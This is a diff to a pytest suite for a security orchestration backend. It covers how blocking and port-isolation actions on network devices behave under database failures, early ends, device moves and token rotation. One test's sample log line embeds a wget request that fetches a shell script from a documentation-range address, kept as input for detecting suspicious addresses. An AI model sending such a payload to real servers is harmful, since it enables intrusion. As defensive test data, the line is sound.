@@ -1,13 +1,14 @@
 """Actions on network devices: from the request of an analyst to the end on the device."""
 
 import json
+import re
 from datetime import datetime, timedelta, timezone
 
 import pytest
 from fastapi import HTTPException, Request
 from fastapi.testclient import TestClient
 from pydantic import ValidationError
-from sqlalchemy.exc import OperationalError
+from sqlalchemy.exc import InternalError, OperationalError
 
 import routers.soar
 import soar.policy
@@ -18,6 +19,7 @@ from security.rbac import PUBLIC_AUTH_PATHS, is_request_authorized
 from soar import actions, devices
 from soar.alerts import activity_summary
 from soar.common import iso
+from soar.drivers import DeviceUnavailable
 from soar.evidence import address_doubts
 from soar_lab import ADMIN, ANALYST, HOSTILE, PASSWORD, VIEWER, FakeDriver, clock, db, lab  # noqa: F401
 
@@ -418,6 +420,22 @@ def test_the_action_says_when_the_executor_does_not_end_it(lab, db):
     assert "executor is not working" in lab.action()["problem"]
 
 
+def test_an_end_asked_during_the_start_is_not_lost(lab, db, monkeypatch):
+    approved(lab, db)
+    apply = FakeDriver.apply
+
+    def end_now_meanwhile(self, *args):
+        apply(self, *args)
+        with lab.sessions() as other:
+            actions.remove_action(other, action_id=1, current_user=ADMIN)
+
+    monkeypatch.setattr(FakeDriver, "apply", end_now_meanwhile)
+    lab.tick()
+    assert lab.action()["state"] == "ENDING"
+    lab.tick()
+    assert lab.action()["state"] == "ENDED" and not lab.fakes["edge"].blocked
+
+
 def test_an_action_that_disappears_from_the_device_is_reported(lab, db):
     approved(lab, db)
     lab.tick()
@@ -455,8 +473,8 @@ def port(lab, db):
     return lab.fakes["switch"]
 
 
-def no_database():
-    raise OperationalError("SELECT 1", {}, Exception("connection refused\nIs the server running?"))
+def no_database(error=OperationalError):
+    raise error("SELECT 1", {}, Exception("connection refused\nIs the server running?"))
 
 
 def test_a_database_that_does_not_answer_gives_one_line_and_a_pause(lab, db, monkeypatch, caplog):
@@ -467,17 +485,27 @@ def test_a_database_that_does_not_answer_gives_one_line_and_a_pause(lab, db, mon
     assert lab.tick() is True
 
 
-@pytest.mark.parametrize("failure", ["no answer", "full disk"])
+def fails_to_write(lab, error=OperationalError, only_new_rows=False):
+    def session():
+        db = lab.sessions()
+        commit = db.commit
+        db.commit = lambda: commit() if only_new_rows and not db.new else (db.rollback(), no_database(error))
+        return db
+
+    return session
+
+
+@pytest.mark.parametrize("failure", ["no answer", "full disk", "no room for a new row", "read only"])
 def test_a_port_is_turned_on_in_time_without_the_database(lab, db, port, monkeypatch, caplog, failure):
     caplog.set_level("INFO", logger="soar.executor")
-
-    def full_disk():
-        session = lab.sessions()
-        session.commit = lambda: (session.rollback(), no_database())
-        return session
-
+    sessions = {
+        "no answer": no_database,
+        "full disk": fails_to_write(lab),
+        "no room for a new row": fails_to_write(lab, only_new_rows=True),
+        "read only": fails_to_write(lab, InternalError),
+    }[failure]
     with monkeypatch.context() as broken:
-        broken.setattr(lab.executor, "_sessions", no_database if failure == "no answer" else full_disk)
+        broken.setattr(lab.executor, "_sessions", sessions)
         lab.tick(minutes=20)
         assert port.blocked
         port.obeys = False
@@ -487,11 +515,47 @@ def test_a_port_is_turned_on_in_time_without_the_database(lab, db, port, monkeyp
         lab.tick(minutes=1)
         assert not port.blocked and "action 1 on switch ended without the database" in caplog.messages
         done = len(port.calls)
+        port.blocked.add("203.0.113.50")  # someone shuts the port by hand: it is not up to the SOC any more
         lab.tick(minutes=1)
-        assert len(port.calls) == done  # once is enough
+        assert len(port.calls) == done
+        port.blocked.clear()
     assert lab.action()["state"] == "ACTIVE"
     lab.tick(minutes=1)
     assert lab.action()["state"] == "ENDED" and lab.action()["outcome"] == "The time is over."
+
+
+def test_an_early_end_does_not_wait_for_the_database(lab, db, port, monkeypatch):
+    actions.remove_action(db, action_id=1, current_user=ADMIN)
+    port.error = "192.0.2.4 does not answer"
+    lab.tick()
+    port.error = None
+    monkeypatch.setattr(lab.executor, "_sessions", no_database)
+    lab.tick(seconds=30)
+    assert not port.blocked
+
+
+def test_an_end_that_cannot_be_written_is_not_repeated(lab, db, port, monkeypatch):
+    actions.remove_action(db, action_id=1, current_user=ADMIN)
+    monkeypatch.setattr(lab.executor, "_sessions", fails_to_write(lab))
+    lab.tick()
+    lab.tick(seconds=30)
+    assert not port.blocked and [call[0] for call in port.calls].count("undo") == 1
+
+
+def test_an_action_ends_once(lab, db, port, monkeypatch):
+    lab.tick(minutes=31)  # this round also checks both devices
+    assert lab.opened == ["switch", "edge", "switch"]
+    assert db.query(SecurityAuditEvent).filter_by(event_type="SOAR_ACTION_ENDED").count() == 1
+    monkeypatch.setattr(lab.executor, "_sessions", no_database)
+    lab.tick()
+    assert not lab.opened
+
+
+def test_an_end_that_fails_is_tried_once_in_a_round(lab, db, port):
+    port.obeys = False
+    lab.tick(minutes=31)
+    assert lab.opened == ["switch", "edge", "switch"]
+    assert [call[0] for call in port.calls].count("undo") == 1
 
 
 def test_an_action_that_cannot_be_written_does_not_stop_the_others(lab, db, port, monkeypatch):
@@ -512,24 +576,68 @@ def test_an_action_that_cannot_be_written_does_not_stop_the_others(lab, db, port
     assert lab.action(1)["state"] == "ENDED" and not port.blocked
 
 
-def test_an_unexpected_failure_shows_on_the_action(lab, db, port, monkeypatch):
-    monkeypatch.setattr(lab.executor, "_compare", lambda *_: 1 / 0)
-    assert lab.tick(minutes=31) is False
-    assert "ZeroDivisionError" in lab.action()["problem"]
+def test_an_unexpected_failure_shows_on_the_action_until_it_is_over(lab, db, monkeypatch):
+    approved(lab, db)
+    with monkeypatch.context() as broken:
+        broken.setattr(lab.executor, "_compare", lambda *_: 1 / 0)
+        assert lab.tick() is False
+        assert "ZeroDivisionError" in lab.action()["problem"]
+    lab.tick(minutes=1)
+    assert lab.action()["state"] == "ACTIVE" and lab.action()["problem"] is None
 
 
 def test_ends_come_first_and_a_silent_device_is_waited_for_once(lab, db, port):
     for target in ("203.0.113.8", "203.0.113.9"):
-        ask(db, target=target)
+        ask(db, target=target, minutes=15)
     lab.tick()
     for number in (2, 3):
         approve(db, number)
     lab.tick()
     lab.fakes["edge"].error = "192.0.2.1 does not answer"
-    lab.tick(minutes=31)
+    lab.now += timedelta(minutes=6)
+    actions.remove_action(db, action_id=1, current_user=ADMIN)
+    lab.tick()
     assert lab.opened[0] == "switch" and lab.opened.count("edge") == 1
     assert lab.action(1)["state"] == "ENDED"
     assert all("does not answer" in lab.action(number)["problem"] for number in (2, 3))
+
+
+def test_a_slow_device_does_not_hold_back_the_ends_of_the_others(lab, db, port):
+    for number in range(8):
+        db.add(
+            SoarAction(
+                device_id=1, device_name="edge", skill="fortigate", action="block_ip", target=f"198.51.100.{number + 1}",
+                minutes=1440, reason="-", state="ACTIVE", dry_run_json='{"place": null}', applied_at=lab.now,
+                expires_at=lab.now + timedelta(days=1), next_check_at=lab.now + timedelta(minutes=28),
+            )
+        )
+    db.commit()
+
+    def slow():
+        lab.now += timedelta(seconds=30)
+
+    lab.fakes["edge"].on_login = slow
+    lab.tick(minutes=28)
+    expires, closed = (datetime.fromisoformat(lab.action()[key]) for key in ("expires_at", "closed_at"))
+    assert timedelta(0) <= closed - expires <= timedelta(seconds=30) and not port.blocked
+
+
+def test_the_first_answer_from_a_new_address_counts(lab, db):
+    """An administrator corrects the address while the executor waits for the old one."""
+    edge = lab.fakes["edge"]
+    approved(lab, db)
+    lab.tick()
+
+    def moved():
+        with lab.sessions() as other:
+            devices.update_device(other, device_id=1, changes={"address": "192.0.2.9"}, current_user=ADMIN)
+        edge.on_login = lambda: None
+        raise DeviceUnavailable("192.0.2.1 does not answer")
+
+    edge.on_login = moved
+    lab.tick(minutes=61)
+    db.expire_all()
+    assert db.get(SoarDevice, 1).status == "OK"
 
 
 def test_the_watchdog_hears_about_every_conversation(lab, db):
@@ -537,7 +645,17 @@ def test_the_watchdog_hears_about_every_conversation(lab, db):
     heard = []
     ask(db)
     lab.tick()
-    assert len(heard) == 1 + len(lab.opened) and lab.opened
+    assert len(heard) == 1 + 2 * len(lab.opened) and lab.opened
+
+
+def test_an_action_the_executor_did_not_look_at_is_not_closed_by_hand(lab, db, port):
+    lab.now += timedelta(minutes=40)  # the executor is stopped
+    actions.remove_action(db, action_id=1, current_user=ADMIN)
+    assert "executor is not working" in lab.action()["problem"] and not lab.action()["closable"]
+    refused(409, actions.close_action, db, action_id=1, reason="It looks over", current_user=ADMIN)
+    db.rollback()
+    lab.tick()
+    assert lab.action()["state"] == "ENDED" and not port.blocked
 
 
 def test_an_action_ends_on_a_device_that_moved(lab, db, port):
@@ -558,9 +676,16 @@ def test_an_administrator_closes_the_action_of_a_device_that_is_gone(lab, db, po
 
     refused(409, close)  # in force
     port.error = "192.0.2.4 does not answer"
-    lab.tick(minutes=31)
+    lab.tick(minutes=6)
+    assert "Not verified" in lab.action()["problem"]
+    refused(409, close)  # still in force
+    actions.remove_action(db, action_id=1, current_user=ADMIN)
+    refused(409, close)  # what went wrong before does not count
+    lab.tick()
     refused(409, close)  # the SOC has just started to try
+    assert not lab.action()["closable"]
     lab.tick(minutes=4)
+    assert lab.action()["closable"]
     refused(403, close, ANALYST)
     closed = close()
     assert closed["state"] == "ENDED" and closed["problem"] is None
@@ -669,13 +794,27 @@ def test_a_switch_gets_the_mac_address_from_a_router_not_from_the_inventory(lab,
     assert any("old-owner" in text for text in lab.action()["dry_run"]["warnings"])
 
 
-@pytest.mark.parametrize("source", ["router", "inventory", "neighbours"])
+def test_a_router_that_cannot_be_asked_stops_the_isolation(lab, db):
+    lab.add_device(name="switch", skill="cisco_smb", address="192.0.2.4")
+    lab.fakes["edge"].error = "192.0.2.1 does not answer"
+    lab.tick(minutes=6)
+    lab.fakes["edge"].error = None  # back, but not checked again yet
+    ask(db, device_id=2, action="isolate_port", target="203.0.113.50", minutes=30)
+    lab.tick()
+    assert "Not connected: edge" in lab.action()["dry_run"]["problems"][0]
+    lab.tick(minutes=6)
+    actions.repeat_dry_run(db, action_id=1, current_user=ANALYST)
+    lab.tick()
+    assert lab.action()["dry_run"]["ok"]
+
+
+@pytest.mark.parametrize("source", ["router", "switch", "inventory", "neighbours"])
 def test_the_port_of_a_protected_machine_stays_on(lab, db, monkeypatch, tmp_path, source):
     """203.0.113.50 is not protected, but the machine that answers for it also has a protected address."""
     lab.add_device(name="switch", skill="cisco_smb", address="192.0.2.4")
     lab.tick()
-    if source == "router":
-        lab.fakes["edge"].addresses = ["203.0.113.50", "192.168.50.3"]
+    if source in ("router", "switch"):
+        lab.fakes["edge" if source == "router" else "switch"].addresses = ["203.0.113.50", "192.168.50.3"]
     elif source == "inventory":
         db.add(ExposureAsset(ip="192.168.50.3", mac="AA-BB-CC-DD-EE-FF"))
         db.commit()
@@ -794,7 +933,18 @@ def test_the_setup_in_place_works_until_the_new_one_is_used(lab, db, router):
     device = db.get(SoarDevice, router)
     device.new_list_token_hash = devices.hash_token("n" * 43)
     db.commit()
+    refused(403, actions.block_list, db, token="n" * 43, client_ip="192.0.2.77")
     assert read_list(db)["count"] == read_list(db, token="n" * 43)["count"] == 0
+    refused(401, read_list, db)
+
+
+def test_a_setup_carries_a_new_token_and_leaves_the_old_one(lab, db, router, monkeypatch):
+    monkeypatch.setattr(devices, "scanner_address", lambda targets: "192.0.2.10")
+    monkeypatch.setattr(devices, "_served_certificate", lambda url: "-----BEGIN CERTIFICATE-----\nAAAA\n-----END CERTIFICATE-----")
+    script = devices.create_setup(db, device_id=router, current_user=ADMIN)["script"]
+    token = re.search(r"Bearer ([\w-]{43})", script)[1]
+    assert read_list(db)["count"] == 0
+    assert read_list(db, token=token)["count"] == 0
     refused(401, read_list, db)
 
 
@@ -877,12 +1027,18 @@ FORGED = "x from 198.51.100.9 port 22 ssh2"
         # Their own address in another field does not hide it.
         ({"srcip": "198.51.100.9", "srcuser": HOSTILE}, login(f"{HOSTILE} from 198.51.100.9", HOSTILE), HOSTILE),
         ({"srcip": HOSTILE, "dstip": "192.0.2.80"}, f"12:30:01 01:02:03:04:05:06 {HOSTILE}:4711 > 192.0.2.80.", None),
-        ({"srcip": f"::ffff:{HOSTILE}"}, f"{HOSTILE} [::ffff:{HOSTILE}] through 127.0.0.1, version 1.2.3.4.5", None),
+        # From the host itself: one of its users, or a tunnel.
+        ({"srcip": "198.51.100.9"}, login(FORGED, "127.0.0.1"), "127.0.0.1"),
+        ({"srcip": "198.51.100.9"}, login(FORGED, "::1"), "::1"),
+        ({"srcip": "198.51.100.9"}, login(FORGED, "192.0.2.5"), "192.0.2.5"),
+        ({"srcip": f"::ffff:{HOSTILE}"}, f"{HOSTILE} [::ffff:{HOSTILE}] through 127.0.0.1 on 192.0.2.5, version 1.2.3.4.5", None),
+        ({"srcip": HOSTILE}, f'{HOSTILE} - - "GET / HTTP/1.1" 404 "Mozilla/5.0 (X11) Chrome/130.0.0.0 Safari/537.36"', None),
+        ({"srcip": HOSTILE}, f'{HOSTILE} - - "GET /?x=wget+http://198.51.100.9/b.sh HTTP/1.1" 404', "198.51.100.9"),
         ({"srcip": HOSTILE}, json.dumps({"src_ip": HOSTILE, "answer": "198.51.100.9"}), None),
     ],
 )
 def test_an_address_that_is_only_in_the_log_line_raises_a_doubt(fields, line, real):
-    alert = json.dumps({"data": fields, "full_log": line})
+    alert = json.dumps({"agent": {"ip": "192.0.2.5"}, "data": fields, "full_log": line})
     doubts = address_doubts(Incident(id=9, raw_alert=alert), fields["srcip"].removeprefix("::ffff:"))
     assert [text.split(". ")[0] for text in doubts] == ([f"The log line of incident #9 also has {real}"] if real else [])
 
